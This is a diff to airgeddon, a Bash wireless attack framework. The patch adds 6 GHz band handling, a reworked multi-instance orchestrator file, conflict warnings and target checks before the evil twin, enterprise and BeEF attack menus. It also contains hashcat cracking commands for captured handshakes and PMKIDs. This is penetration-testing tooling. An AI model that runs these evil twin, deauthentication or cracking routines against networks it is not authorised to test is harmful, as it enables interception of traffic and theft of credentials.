@@ -6188,8 +7177,14 @@ function print_all_target_vars_et() {
 
 	if [ -n "${channel}" ]; then
 		language_strings "${language}" 44 "blue"
+		if [ -n "${target_band_id}" ]; then
+			language_strings "${language}" 832 "blue"
+		else
+			language_strings "${language}" 836 "blue"
+		fi
 	else
 		language_strings "${language}" 273 "blue"
+		language_strings "${language}" 836 "blue"
 	fi
 
 	if [ -n "${essid}" ]; then
@@ -6210,10 +7205,10 @@ function print_et_target_vars() {
 
 	if [ "${et_dos_attack}" = "Deauther" ]; then
 		if [ -n "${deauther_primary_interface}" ]; then
-			language_strings "${language}" 812 "blue"
+			language_strings "${language}" 864 "blue"
 		fi
 		if [ -n "${deauther_secondary_interface}" ]; then
-			language_strings "${language}" 813 "blue"
+			language_strings "${language}" 865 "blue"
 		fi
 	fi
 
@@ -6225,8 +7220,14 @@ function print_et_target_vars() {
 
 	if [ -n "${channel}" ]; then
 		language_strings "${language}" 44 "blue"
+		if [ -n "${target_band_id}" ]; then
+			language_strings "${language}" 832 "blue"
+		else
+			language_strings "${language}" 836 "blue"
+		fi
 	else
 		language_strings "${language}" 273 "blue"
+		language_strings "${language}" 836 "blue"
 	fi
 
 	if [ -n "${essid}" ]; then
@@ -6240,7 +7241,7 @@ function print_et_target_vars() {
 	fi
 
 	if [ -n "${secondary_bssid}" ]; then
-		language_strings "${language}" 807 "blue"
+		language_strings "${language}" 859 "blue"
 	fi
 
 	if [ "${current_menu}" != "et_dos_menu" ]; then
@@ -6277,8 +7278,14 @@ function print_all_target_vars_wps() {
 
 	if [ -n "${wps_channel}" ]; then
 		language_strings "${language}" 336 "blue"
+		if [ -n "${wps_target_band_id}" ]; then
+			language_strings "${language}" 833 "blue"
+		else
+			language_strings "${language}" 837 "blue"
+		fi
 	else
 		language_strings "${language}" 340 "blue"
+		language_strings "${language}" 837 "blue"
 	fi
 
 	if [ -n "${wps_essid}" ]; then
@@ -6451,6 +7458,7 @@ function initialize_menu_options_dependencies() {
 	enterprise_certificates_dependencies=("${optional_tools_names[22]}")
 	pmkid_dependencies=("${optional_tools_names[23]}" "${optional_tools_names[24]}")
 	wpa3_downgrade_attack_dependencies=("${optional_tools_names[23]}" "${optional_tools_names[28]}" "${optional_tools_names[29]}" "${optional_tools_names[25]}")
+	wpa3_mfp_analysis_dependencies=("${optional_tools_names[25]}")
 }
 
 #Set possible changes for some commands that can be found in different ways depending on the O.S.
@@ -6564,6 +7572,8 @@ function initialize_menu_and_print_selections() {
 			et_mode=""
 			et_processes=()
 			secondary_wifi_interface=""
+			secondary_phy_interface=""
+			register_selected_interface "secondary" "" ""
 			secondary_bssid=""
 			secondary_essid=""
 			secondary_channel=""
@@ -6585,6 +7595,8 @@ function initialize_menu_and_print_selections() {
 			et_mode=""
 			et_processes=()
 			secondary_wifi_interface=""
+			secondary_phy_interface=""
+			register_selected_interface "secondary" "" ""
 			et_enterprise_attack_adapter_prerequisites_ok=0
 			print_iface_selected
 			print_all_target_vars
@@ -6637,6 +7649,11 @@ function initialize_menu_and_print_selections() {
 					language_strings "${language}" 182 "blue"
 				fi
 			fi
+			if [[ " ${plugins_enabled[*]} " == *" wpa3_cookie_guzzler "* ]]; then
+				if [ -n "${secondary_wifi_interface}" ]; then
+					language_strings "${language}" 512 "blue"
+				fi
+			fi
 		;;
 		*)
 			if ! hookable_for_menus; then
@@ -6660,7 +7677,7 @@ function clean_env_vars() {
 
 	debug_print
 
-	unset AIRGEDDON_AUTO_UPDATE AIRGEDDON_SKIP_INTRO AIRGEDDON_BASIC_COLORS AIRGEDDON_EXTENDED_COLORS AIRGEDDON_AUTO_CHANGE_LANGUAGE AIRGEDDON_SILENT_CHECKS AIRGEDDON_PRINT_HINTS AIRGEDDON_5GHZ_ENABLED AIRGEDDON_FORCE_IPTABLES AIRGEDDON_FORCE_NETWORK_MANAGER_KILLING AIRGEDDON_MDK_VERSION AIRGEDDON_PLUGINS_ENABLED AIRGEDDON_EVIL_TWIN_ESSID_STRIPPING AIRGEDDON_DEVELOPMENT_MODE AIRGEDDON_DEBUG_MODE AIRGEDDON_WINDOWS_HANDLING
+	unset AIRGEDDON_AUTO_UPDATE AIRGEDDON_SKIP_INTRO AIRGEDDON_BASIC_COLORS AIRGEDDON_EXTENDED_COLORS AIRGEDDON_AUTO_CHANGE_LANGUAGE AIRGEDDON_SILENT_CHECKS AIRGEDDON_PRINT_HINTS AIRGEDDON_5GHZ_ENABLED AIRGEDDON_6GHZ_ENABLED AIRGEDDON_FORCE_IPTABLES AIRGEDDON_FORCE_NETWORK_MANAGER_KILLING AIRGEDDON_MDK_VERSION AIRGEDDON_PLUGINS_ENABLED AIRGEDDON_EVIL_TWIN_ESSID_STRIPPING AIRGEDDON_EVIL_TWIN_SOUNDS AIRGEDDON_DEVELOPMENT_MODE AIRGEDDON_DEBUG_MODE AIRGEDDON_WINDOWS_HANDLING
 }
 
 #Control the status of the routing taking into consideration instances orchestration
@@ -6677,39 +7694,45 @@ function control_routing_status() {
 	if [ "${1}" = "start" ]; then
 		readarray -t AIRGEDDON_PIDS 2> /dev/null < <(cat < "${system_tmpdir}${ag_orchestrator_file}" 2> /dev/null)
 		for item in "${AIRGEDDON_PIDS[@]}"; do
-			[[ "${item}" =~ ^(et)?([0-9]+)(rs[0-1])?$ ]] && etset="${BASH_REMATCH[1]}" && agpid="${BASH_REMATCH[2]}"
-			if [ -z "${saved_routing_status_found}" ]; then
-				[[ "${item}" =~ ^(et)?([0-9]+)(rs[0-1])?$ ]] && saved_routing_status_found="${BASH_REMATCH[3]}"
-			fi
+			if [[ "${item}" =~ ^([0-9]+):et([01]):rs(-|[01]):main_iface=([^:]+):main_phy=([^:]+):secondary_iface=([^:]+):secondary_phy=([^:]+)$ ]]; then
+				agpid="${BASH_REMATCH[1]}"
+				etset="${BASH_REMATCH[2]}"
+				if [[ -z "${saved_routing_status_found}" ]] && [[ "${BASH_REMATCH[3]}" != "-" ]]; then
+					saved_routing_status_found="${BASH_REMATCH[3]}"
+				fi
 
-			if [[ "${agpid_to_use}" = "${agpid}" ]] && [[ "${etset}" != "et" ]]; then
-				sed -ri "s:^(${agpid}):et\1:" "${system_tmpdir}${ag_orchestrator_file}" 2> /dev/null
+				if [[ "${agpid_to_use}" = "${agpid}" ]] && [[ "${etset}" -eq 0 ]]; then
+					sed -ri "s|^(${agpid}:)et0:|\1et1:|" "${system_tmpdir}${ag_orchestrator_file}" 2> /dev/null
+				fi
 			fi
 		done
 
 		if [ -z "${saved_routing_status_found}" ]; then
 			original_routing_status=$(cat /proc/sys/net/ipv4/ip_forward)
-			sed -ri "s:^(et${agpid_to_use})$:\1rs${original_routing_status}:" "${system_tmpdir}${ag_orchestrator_file}" 2> /dev/null
+			sed -ri "s|^(${agpid_to_use}:et1:)rs-:|\1rs${original_routing_status}:|" "${system_tmpdir}${ag_orchestrator_file}" 2> /dev/null
 		fi
 	else
 		readarray -t AIRGEDDON_PIDS 2> /dev/null < <(cat < "${system_tmpdir}${ag_orchestrator_file}" 2> /dev/null)
 		for item in "${AIRGEDDON_PIDS[@]}"; do
-			[[ "${item}" =~ ^(et)?([0-9]+)(rs[0-1])?$ ]] && etset="${BASH_REMATCH[1]}" && agpid="${BASH_REMATCH[2]}"
-			if [ -z "${saved_routing_status_found}" ]; then
-				[[ "${item}" =~ ^(et)?([0-9]+)(rs[0-1])?$ ]] && saved_routing_status_found="${BASH_REMATCH[3]}"
-			fi
+			if [[ "${item}" =~ ^([0-9]+):et([01]):rs(-|[01]):main_iface=([^:]+):main_phy=([^:]+):secondary_iface=([^:]+):secondary_phy=([^:]+)$ ]]; then
+				agpid="${BASH_REMATCH[1]}"
+				etset="${BASH_REMATCH[2]}"
+				if [[ -z "${saved_routing_status_found}" ]] && [[ "${BASH_REMATCH[3]}" != "-" ]]; then
+					saved_routing_status_found="${BASH_REMATCH[3]}"
+				fi
 
-			if [[ "${agpid_to_use}" = "${agpid}" ]] && [[ "${etset}" = "et" ]]; then
-				sed -ri "s:^(et${agpid}):${agpid}:" "${system_tmpdir}${ag_orchestrator_file}" 2> /dev/null
-			fi
+				if [[ "${agpid_to_use}" = "${agpid}" ]] && [[ "${etset}" -eq 1 ]]; then
+					sed -ri "s|^(${agpid}:)et1:|\1et0:|" "${system_tmpdir}${ag_orchestrator_file}" 2> /dev/null
+				fi
 
-			if [[ "${agpid_to_use}" != "${agpid}" ]] && [[ "${etset}" = "et" ]]; then
-				et_still_running=1
+				if [[ "${agpid_to_use}" != "${agpid}" ]] && [[ "${etset}" -eq 1 ]]; then
+					et_still_running=1
+				fi
 			fi
 		done
 
 		if [[ -n "${saved_routing_status_found}" ]] && [[ "${et_still_running}" -eq 0 ]]; then
-			original_routing_status="${saved_routing_status_found//[^0-9]/}"
+			original_routing_status="${saved_routing_status_found}"
 			echo "${original_routing_status}" > /proc/sys/net/ipv4/ip_forward 2> /dev/null
 		fi
 	fi
@@ -6720,13 +7743,14 @@ function clean_tmpfiles() {
 
 	debug_print
 
+	restore_kea_runtime_dir
+	if [ -n "${kea_file_prefix}" ]; then
+		rm -rf "${kea_runtime_dir}${kea_file_prefix}"* > /dev/null 2>&1
+	fi
+
 	if [ "${1}" = "exit_script" ]; then
 		rm -rf "${tmpdir}" > /dev/null 2>&1
 		rm -rf "${scriptfolder}${hostapd_wpe_default_log}" > /dev/null 2>&1
-
-		if [ "${dhcpd_path_changed}" -eq 1 ]; then
-			rm -rf "${dhcp_path}" > /dev/null 2>&1
-		fi
 
 		if [ "${beef_found}" -eq 1 ]; then
 			rm -rf "${beef_path}${beef_file}" > /dev/null 2>&1
@@ -6758,7 +7782,6 @@ function clean_tmpfiles() {
 		rm -rf "${tmpdir}${hostapd_wpe_file}" > /dev/null 2>&1
 		rm -rf "${tmpdir}${hostapd_wpe_log}" > /dev/null 2>&1
 		rm -rf "${scriptfolder}${hostapd_wpe_default_log}" > /dev/null 2>&1
-		rm -rf "${tmpdir}${dhcpd_file}" > /dev/null 2>&1
 		rm -rf "${tmpdir}${dnsmasq_file}" > /dev/null 2>&1
 		rm -rf "${tmpdir}${control_et_file}" > /dev/null 2>&1
 		rm -rf "${tmpdir}${control_enterprise_file}" > /dev/null 2>&1
@@ -6785,16 +7808,15 @@ function clean_tmpfiles() {
 		rm -rf "${tmpdir}${wepdir}" > /dev/null 2>&1
 		rm -rf "${tmpdir}dos_pm"* > /dev/null 2>&1
 		rm -rf "${tmpdir}${channelfile}" > /dev/null 2>&1
+		rm -rf "${tmpdir}${bandfile}" > /dev/null 2>&1
 		rm -rf "${tmpdir}${wep_besside_log}" > /dev/null 2>&1
 		rm -rf "${tmpdir}wep.cap" > /dev/null 2>&1
 		rm -rf "${tmpdir}wps.cap" > /dev/null 2>&1
 		rm -rf "${tmpdir}besside.log" > /dev/null 2>&1
 		rm -rf "${tmpdir}decloak.log" > /dev/null 2>&1
 		rm -rf "${tmpdir}agwpa3"* > /dev/null 2>&1
-	fi
-
-	if [ "${dhcpd_path_changed}" -eq 1 ]; then
-		rm -rf "${dhcp_path}" > /dev/null 2>&1
+		rm -rf "${tmpdir}cookie_guzzler"* > /dev/null 2>&1
+		rm -rf "${tmpdir}mfp_analysis"* > /dev/null 2>&1
 	fi
 
 	if [ "${beef_found}" -eq 1 ]; then
@@ -6837,6 +7859,18 @@ function restore_iptables_nftables() {
 		"${iptables_cmd}" -f "${system_tmpdir}${routing_tmp_file}" 2> /dev/null
 	else
 		"${iptables_cmd}-restore" < "${system_tmpdir}${routing_tmp_file}" 2> /dev/null
+	fi
+}
+
+#Check NAT support
+function check_iptables_nftables_nat_support() {
+
+	debug_print
+
+	if [ "${iptables_nftables}" -eq 1 ]; then
+		printf '%s\n' "add table ip nat_airgeddon_check_${$}" "add chain ip nat_airgeddon_check_${$} prerouting_airgeddon_check { type nat hook prerouting priority -100; }" | "${iptables_cmd}" --check -f - > /dev/null 2>&1
+	else
+		"${iptables_cmd}" -t nat -L -n > /dev/null 2>&1
 	fi
 }
 
@@ -7186,10 +8220,12 @@ function create_instance_orchestrator_file() {
 
 		readarray -t AIRGEDDON_PIDS 2> /dev/null < <(cat < "${system_tmpdir}${ag_orchestrator_file}" 2> /dev/null)
 		for item in "${AIRGEDDON_PIDS[@]}"; do
-			[[ "${item}" =~ ^(et)?([0-9]+)(rs[0-1])?$ ]] && agpid="${BASH_REMATCH[2]}"
-			if ps -p "${agpid}" > /dev/null 2>&1; then
-				airgeddon_pid_alive=1
-				break
+			if [[ "${item}" =~ ^([0-9]+):et[01]:rs(-|[01]):main_iface=[^:]+:main_phy=[^:]+:secondary_iface=[^:]+:secondary_phy=[^:]+$ ]]; then
+				agpid="${BASH_REMATCH[1]}"
+				if ps -p "${agpid}" > /dev/null 2>&1; then
+					airgeddon_pid_alive=1
+					break
+				fi
 			fi
 		done
 
@@ -7216,11 +8252,110 @@ function register_instance_pid() {
 	debug_print
 
 	if [ -f "${system_tmpdir}${ag_orchestrator_file}" ]; then
-		if ! grep -q "${agpid_to_use}" "${system_tmpdir}${ag_orchestrator_file}"; then
+		if ! grep -Eq "^${agpid_to_use}:" "${system_tmpdir}${ag_orchestrator_file}"; then
 			{
-			echo "${agpid_to_use}"
+			echo "${agpid_to_use}:et0:rs-:main_iface=-:main_phy=-:secondary_iface=-:secondary_phy=-"
 			} >> "${system_tmpdir}${ag_orchestrator_file}"
 		fi
+	fi
+}
+
+#Update selected wireless interface data in the orchestrator file
+function update_orchestrator_interface() {
+
+	debug_print
+
+	local interface_role="${1}"
+	local interface_name="${2}"
+	local interface_phy="${3}"
+
+	if [[ -z "${interface_name}" ]] || [[ -z "${interface_phy}" ]]; then
+		interface_name="-"
+		interface_phy="-"
+	fi
+
+	interface_name="${interface_name//\\/\\\\}"
+	interface_name="${interface_name//&/\\&}"
+	interface_name="${interface_name//|/\\|}"
+
+	case "${interface_role}" in
+		"main")
+			sed -ri "s|^(${agpid_to_use}:et[01]:rs[-01]:)main_iface=[^:]+:main_phy=[^:]+:|\1main_iface=${interface_name}:main_phy=${interface_phy}:|" "${system_tmpdir}${ag_orchestrator_file}" 2> /dev/null
+		;;
+		"secondary")
+			sed -ri "s|^(${agpid_to_use}:et[01]:rs[-01]:main_iface=[^:]+:main_phy=[^:]+:)secondary_iface=[^:]+:secondary_phy=[^:]+$|\1secondary_iface=${interface_name}:secondary_phy=${interface_phy}|" "${system_tmpdir}${ag_orchestrator_file}" 2> /dev/null
+		;;
+	esac
+}
+
+#Warn if a wireless interface is selected in another airgeddon instance
+function check_interface_multi_instance_conflict() {
+
+	debug_print
+
+	local selected_interface_phy="${1}"
+	local conflicting_interface_name=""
+	local conflicting_interface_phy=""
+	local conflicting_interface_role=""
+	local conflicting_instance_found=0
+	local agpid=""
+	local main_interface_name=""
+	local main_interface_phy=""
+	local secondary_interface_name=""
+	local secondary_interface_phy=""
+
+	readarray -t AIRGEDDON_PIDS 2> /dev/null < <(cat < "${system_tmpdir}${ag_orchestrator_file}" 2> /dev/null)
+	for item in "${AIRGEDDON_PIDS[@]}"; do
+		if [[ "${item}" =~ ^([0-9]+):et[01]:rs(-|[01]):main_iface=([^:]+):main_phy=([^:]+):secondary_iface=([^:]+):secondary_phy=([^:]+)$ ]]; then
+			agpid="${BASH_REMATCH[1]}"
+			main_interface_name="${BASH_REMATCH[3]}"
+			main_interface_phy="${BASH_REMATCH[4]}"
+			secondary_interface_name="${BASH_REMATCH[5]}"
+			secondary_interface_phy="${BASH_REMATCH[6]}"
+
+			if [[ "${agpid}" != "${agpid_to_use}" ]] && ps -p "${agpid}" > /dev/null 2>&1; then
+				if [ "${selected_interface_phy}" = "${main_interface_phy}" ]; then
+					conflicting_interface_name="${main_interface_name}"
+					conflicting_interface_phy="${main_interface_phy}"
+					conflicting_interface_role=$(replace_string_vars "${language}" 849)
+					echo
+					language_strings "${language}" 851 "yellow"
+					conflicting_instance_found=1
+				fi
+
+				if [ "${selected_interface_phy}" = "${secondary_interface_phy}" ]; then
+					conflicting_interface_name="${secondary_interface_name}"
+					conflicting_interface_phy="${secondary_interface_phy}"
+					conflicting_interface_role=$(replace_string_vars "${language}" 850)
+					echo
+					language_strings "${language}" 851 "yellow"
+					conflicting_instance_found=1
+				fi
+			fi
+		fi
+	done
+
+	if [ "${conflicting_instance_found}" -eq 1 ]; then
+		echo
+		language_strings "${language}" 852 "yellow"
+		language_strings "${language}" 115 "read"
+	fi
+}
+
+#Register a selected wireless interface and optionally check for multi-instance conflicts
+function register_selected_interface() {
+
+	debug_print
+
+	local interface_role="${1}"
+	local interface_name="${2}"
+	local interface_phy="${3}"
+	local check_conflicts="${4}"
+
+	update_orchestrator_interface "${interface_role}" "${interface_name}" "${interface_phy}"
+
+	if [[ "${check_conflicts}" = "check_conflicts" ]] && [[ -n "${interface_phy}" ]]; then
+		check_interface_multi_instance_conflict "${interface_phy}"
 	fi
 }
 
@@ -7233,9 +8368,11 @@ function detect_running_instances() {
 
 	readarray -t AIRGEDDON_PIDS 2> /dev/null < <(cat < "${system_tmpdir}${ag_orchestrator_file}" 2> /dev/null)
 	for item in "${AIRGEDDON_PIDS[@]}"; do
-		[[ "${item}" =~ ^(et)?([0-9]+)(rs[0-1])?$ ]] && agpid="${BASH_REMATCH[2]}"
-		if [[ "${agpid}" != "${BASHPID}" ]] && ps -p "${agpid}" > /dev/null 2>&1; then
-			airgeddon_running_instances_counter=$((airgeddon_running_instances_counter + 1))
+		if [[ "${item}" =~ ^([0-9]+):et[01]:rs(-|[01]):main_iface=[^:]+:main_phy=[^:]+:secondary_iface=[^:]+:secondary_phy=[^:]+$ ]]; then
+			agpid="${BASH_REMATCH[1]}"
+			if [[ "${agpid}" != "${BASHPID}" ]] && ps -p "${agpid}" > /dev/null 2>&1; then
+				airgeddon_running_instances_counter=$((airgeddon_running_instances_counter + 1))
+			fi
 		fi
 	done
 
@@ -7251,11 +8388,12 @@ function is_first_routing_modifier_airgeddon_instance() {
 
 	readarray -t AIRGEDDON_PIDS 2> /dev/null < <(cat <"${system_tmpdir}${ag_orchestrator_file}" 2> /dev/null)
 	for item in "${AIRGEDDON_PIDS[@]}"; do
-		[[ "${item}" =~ ^(et)?([0-9]+)rs[0-1]$ ]] && agpid="${BASH_REMATCH[2]}"
-
-		if [ "${agpid}" = "${BASHPID}" ]; then
-			clean_all_iptables_nftables=0
-			return 0
+		if [[ "${item}" =~ ^([0-9]+):et[01]:rs[01]:main_iface=[^:]+:main_phy=[^:]+:secondary_iface=[^:]+:secondary_phy=[^:]+$ ]]; then
+			agpid="${BASH_REMATCH[1]}"
+			if [ "${agpid}" = "${BASHPID}" ]; then
+				clean_all_iptables_nftables=0
+				return 0
+			fi
 		fi
 	done
 
@@ -7271,10 +8409,11 @@ function is_last_airgeddon_instance() {
 
 	readarray -t AIRGEDDON_PIDS 2> /dev/null < <(cat <"${system_tmpdir}${ag_orchestrator_file}" 2> /dev/null)
 	for item in "${AIRGEDDON_PIDS[@]}"; do
-		[[ "${item}" =~ ^(et)?([0-9]+)(rs[0-1])?$ ]] && agpid="${BASH_REMATCH[2]}"
-
-		if [[ "${agpid}" != "${agpid_to_use}" ]] && ps -p "${agpid}" > /dev/null 2>&1; then
-			return 1
+		if [[ "${item}" =~ ^([0-9]+):et[01]:rs(-|[01]):main_iface=[^:]+:main_phy=[^:]+:secondary_iface=[^:]+:secondary_phy=[^:]+$ ]]; then
+			agpid="${BASH_REMATCH[1]}"
+			if [[ "${agpid}" != "${agpid_to_use}" ]] && ps -p "${agpid}" > /dev/null 2>&1; then
+				return 1
+			fi
 		fi
 	done
 
@@ -7368,6 +8507,7 @@ function enterprise_attacks_menu() {
 
 	debug_print
 
+	restore_terminal_output
 	clear
 	language_strings "${language}" 84 "title"
 	current_menu="enterprise_attacks_menu"
@@ -7435,7 +8575,20 @@ function enterprise_attacks_menu() {
 					if [ "${et_enterprise_attack_adapter_prerequisites_ok}" -eq 1 ]; then
 						if custom_certificates_integration; then
 							enterprise_mode="smooth"
-							et_dos_menu "enterprise"
+							local et_target_ready=1
+							if [[ -z ${bssid} ]] || [[ -z ${essid} ]] || [[ -z ${channel} ]] || [[ "${essid}" = "(Hidden Network)" ]]; then
+								echo
+								language_strings "${language}" 125 "yellow"
+								language_strings "${language}" 115 "read"
+								if ! explore_for_targets_option "WPA" "enterprise"; then
+									et_target_ready=0
+								fi
+							fi
+							if [ "${et_target_ready}" -eq 1 ]; then
+								if check_6ghz_thirdparty_tools_compatibility; then
+									et_dos_menu "enterprise"
+								fi
+							fi
 						fi
 					fi
 				else
@@ -7463,7 +8616,20 @@ function enterprise_attacks_menu() {
 					if [ "${et_enterprise_attack_adapter_prerequisites_ok}" -eq 1 ]; then
 						if custom_certificates_integration; then
 							enterprise_mode="noisy"
-							et_dos_menu "enterprise"
+							local et_target_ready=1
+							if [[ -z ${bssid} ]] || [[ -z ${essid} ]] || [[ -z ${channel} ]] || [[ "${essid}" = "(Hidden Network)" ]]; then
+								echo
+								language_strings "${language}" 125 "yellow"
+								language_strings "${language}" 115 "read"
+								if ! explore_for_targets_option "WPA" "enterprise"; then
+									et_target_ready=0
+								fi
+							fi
+							if [ "${et_target_ready}" -eq 1 ]; then
+								if check_6ghz_thirdparty_tools_compatibility; then
+									et_dos_menu "enterprise"
+								fi
+							fi
 						fi
 					fi
 				else
@@ -7500,6 +8666,7 @@ function evil_twin_attacks_menu() {
 
 	debug_print
 
+	restore_terminal_output
 	clear
 	language_strings "${language}" 253 "title"
 	current_menu="evil_twin_attacks_menu"
@@ -7520,7 +8687,7 @@ function evil_twin_attacks_menu() {
 	language_strings "${language}" 396
 	language_strings "${language}" 262 "separator"
 	language_strings "${language}" 263 et_captive_portal_dependencies[@]
-	language_strings "${language}" 815 et_unverified_portal_dependencies[@]
+	language_strings "${language}" 868 et_unverified_portal_dependencies[@]
 	print_hint
 
 	read -rp "> " et_option
@@ -7562,11 +8729,19 @@ function evil_twin_attacks_menu() {
 						ports_needed["udp"]="${dhcp_port}"
 						if check_busy_ports; then
 							et_mode="et_onlyap"
-							echo
-							language_strings "${language}" 316 "yellow"
-							language_strings "${language}" 115 "read"
-							if explore_for_targets_option "WPA"; then
-								et_dos_menu
+							local et_target_ready=1
+							if [[ -z ${bssid} ]] || [[ -z ${essid} ]] || [[ -z ${channel} ]] || [[ "${essid}" = "(Hidden Network)" ]]; then
+								echo
+								language_strings "${language}" 125 "yellow"
+								language_strings "${language}" 115 "read"
+								if ! explore_for_targets_option "WPA"; then
+									et_target_ready=0
+								fi
+							fi
+							if [ "${et_target_ready}" -eq 1 ]; then
+								if check_6ghz_thirdparty_tools_compatibility; then
+									et_dos_menu
+								fi
 							fi
 						fi
 					fi
@@ -7599,11 +8774,19 @@ function evil_twin_attacks_menu() {
 						ports_needed["udp"]="${dhcp_port}"
 						if check_busy_ports; then
 							et_mode="et_sniffing"
-							echo
-							language_strings "${language}" 316 "yellow"
-							language_strings "${language}" 115 "read"
-							if explore_for_targets_option "WPA"; then
-								et_dos_menu
+							local et_target_ready=1
+							if [[ -z ${bssid} ]] || [[ -z ${essid} ]] || [[ -z ${channel} ]] || [[ "${essid}" = "(Hidden Network)" ]]; then
+								echo
+								language_strings "${language}" 125 "yellow"
+								language_strings "${language}" 115 "read"
+								if ! explore_for_targets_option "WPA"; then
+									et_target_ready=0
+								fi
+							fi
+							if [ "${et_target_ready}" -eq 1 ]; then
+								if check_6ghz_thirdparty_tools_compatibility; then
+									et_dos_menu
+								fi
 							fi
 						fi
 					fi
@@ -7642,11 +8825,19 @@ function evil_twin_attacks_menu() {
 							ports_needed["udp"]="${dhcp_port} ${bettercap_dns_port}"
 							if check_busy_ports; then
 								et_mode="et_sniffing_sslstrip2"
-								echo
-								language_strings "${language}" 316 "yellow"
-								language_strings "${language}" 115 "read"
-								if explore_for_targets_option "WPA"; then
-									et_dos_menu
+								local et_target_ready=1
+								if [[ -z ${bssid} ]] || [[ -z ${essid} ]] || [[ -z ${channel} ]] || [[ "${essid}" = "(Hidden Network)" ]]; then
+									echo
+									language_strings "${language}" 125 "yellow"
+									language_strings "${language}" 115 "read"
+									if ! explore_for_targets_option "WPA"; then
+										et_target_ready=0
+									fi
+								fi
+								if [ "${et_target_ready}" -eq 1 ]; then
+									if check_6ghz_thirdparty_tools_compatibility; then
+										et_dos_menu
+									fi
 								fi
 							fi
 						fi
@@ -7687,13 +8878,13 @@ function evil_twin_attacks_menu() {
 								et_portal_without_handshake=1
 								et_dos_attack="Deauther"
 								dos_pursuit_mode=0
-								language_strings "${language}" 817 "yellow"
-								if explore_for_targets_option "WPA3" "" "secondary" && select_deauther_interfaces && ask_deauther_instance_count; then
+								language_strings "${language}" 867 "yellow"
+								if explore_for_targets_option "WPA3" "" "secondary" && check_6ghz_thirdparty_tools_compatibility && check_6ghz_thirdparty_tools_compatibility "secondary" && select_deauther_interfaces && ask_deauther_instance_count; then
 									et_prerequisites
 								fi
 							else
-								et_dos_menu
-							fi
+									et_dos_menu
+								fi
 						fi
 					fi
 				else
@@ -7785,11 +8976,19 @@ function beef_pre_menu() {
 						if check_busy_ports; then
 
 							et_mode="et_sniffing_sslstrip2_beef"
-							echo
-							language_strings "${language}" 316 "yellow"
-							language_strings "${language}" 115 "read"
-							if explore_for_targets_option "WPA"; then
-								et_dos_menu
+							local et_target_ready=1
+							if [[ -z ${bssid} ]] || [[ -z ${essid} ]] || [[ -z ${channel} ]] || [[ "${essid}" = "(Hidden Network)" ]]; then
+								echo
+								language_strings "${language}" 125 "yellow"
+								language_strings "${language}" 115 "read"
+								if ! explore_for_targets_option "WPA"; then
+									et_target_ready=0
+								fi
+							fi
+							if [ "${et_target_ready}" -eq 1 ]; then
+								if check_6ghz_thirdparty_tools_compatibility; then
+									et_dos_menu
+								fi
 							fi
 						fi
 					fi
@@ -8827,7 +10026,6 @@ function check_certificates_in_capture_file() {
 	debug_print
 
 	local cert
-	declare -ga certificates_array
 
 	while read -r hexcert; do
 		cert=$(printf "${hexcert}" 2> /dev/null | openssl x509 -inform DER -outform PEM 2> /dev/null)
@@ -8847,7 +10045,6 @@ function check_identities_in_capture_file() {
 
 	debug_print
 
-	declare -ga identities_array
 	readarray -t identities_array < <(tshark -r "${tmpdir}identities_certificates"*.cap -Y "(eap && wlan.addr == ${bssid} && eap.identity)" -T fields -e eap.identity 2> /dev/null | sort -u)
 
 	if [ "${#identities_array[@]}" -eq 0 ]; then
@@ -9156,7 +10353,7 @@ function check_hashcat_hashes_format() {
 	if hcxhashtool --info=stdout --hccapx-in="${1}" > /dev/null 2>&1; then
 		deprecated_hash_matched=1
 	else
-		first_hash_line=$(head -n 1 "${1}" 2>/dev/null)
+		IFS= read -r first_hash_line < "${1}"
 
 		if [[ -z "${first_hash_line}" ]]; then
 			echo
@@ -9166,7 +10363,7 @@ function check_hashcat_hashes_format() {
 		fi
 	fi
 
-	if [[ "${first_hash_line}" =~ ^WPA\*[0-9]{2}\*[0-9a-fA-F]{32}\*([0-9a-fA-F]{12}\*){2}[0-9a-fA-F]{16,50}\*+.*$ ]]; then
+	if [[ "${first_hash_line}" =~ ^WPA\*[0-9]{2}\*[0-9a-fA-F]{32}\*([0-9a-fA-F]{12}\*){2}[0-9a-fA-F]{2,64}\*.+$ ]]; then
 		plain_text_hash_matched=1
 	fi
 
@@ -9193,7 +10390,6 @@ function check_hashcat_hashes_format() {
 			language_strings "${language}" 115 "read"
 			return 1
 		fi
-
 	else
 		echo
 		language_strings "${language}" 676 "red"
@@ -9914,6 +11110,7 @@ function manage_wep_besside_pot() {
 		echo ""
 		echo -e "BSSID: ${bssid}"
 		echo -e "${wep_texts[${language},2]}: ${channel}"
+		echo -e "${wep_texts[${language},7]}: ${target_band_id}"
 		echo -e "ESSID: ${essid}"
 		echo ""
 		echo "---------------"
@@ -10204,8 +11401,10 @@ function write_enterprise_passwords_file() {
 	date +%Y-%m-%d
 	echo "${enterprise_texts[${language},11]}"
 	echo ""
-	echo "ESSID: ${essid}"
 	echo "BSSID: ${bssid}"
+	echo "${enterprise_texts[${language},1]}: ${channel}"
+	echo "${enterprise_texts[${language},12]}: ${target_band_id}"
+	echo "ESSID: ${essid}"
 	echo ""
 	echo "---------------"
 	echo ""
@@ -10581,7 +11780,7 @@ function exec_hashcat_dictionary_attack() {
 	if [ "${1}" = "personal_handshake_pmkid_capture" ]; then
 		hashcat_cmd="hashcat -m ${hashcat_handshake_cracking_plugin} -a 0 \"${tmpdir}${hashcat_tmp_file}\" \"${DICTIONARY}\" --potfile-disable -o \"${tmpdir}${hashcat_pot_tmp}\"${hashcat_cmd_fix} | tee \"${tmpdir}${hashcat_output_file}\" ${colorize}"
 	elif [ "${1}" = "personal_handshake_pmkid_hash" ]; then
-		hashcat_cmd="hashcat -m ${hashcat_handshake_cracking_plugin} -a 0 \"${tmpdir}${hashcat_tmp_file}\" \"${DICTIONARY}\" --potfile-disable -o \"${tmpdir}${hashcat_pot_tmp}\"${hashcat_cmd_fix} | tee \"${tmpdir}${hashcat_output_file}\" ${colorize}"
+		hashcat_cmd="hashcat -m ${hashcat_pmkid_cracking_plugin} -a 0 \"${tmpdir}${hashcat_tmp_file}\" \"${DICTIONARY}\" --potfile-disable -o \"${tmpdir}${hashcat_pot_tmp}\"${hashcat_cmd_fix} | tee \"${tmpdir}${hashcat_output_file}\" ${colorize}"
 	else
 		rm -rf "${tmpdir}hctmp"* > /dev/null 2>&1
 		hashcat_cmd="hashcat -m ${hashcat_enterprise_cracking_plugin} -a 0 \"${hashcatenterpriseenteredpath}\" \"${DICTIONARY}\" --potfile-disable -o \"${tmpdir}${hashcat_pot_tmp}\"${hashcat_cmd_fix} | tee \"${tmpdir}${hashcat_output_file}\" ${colorize}"
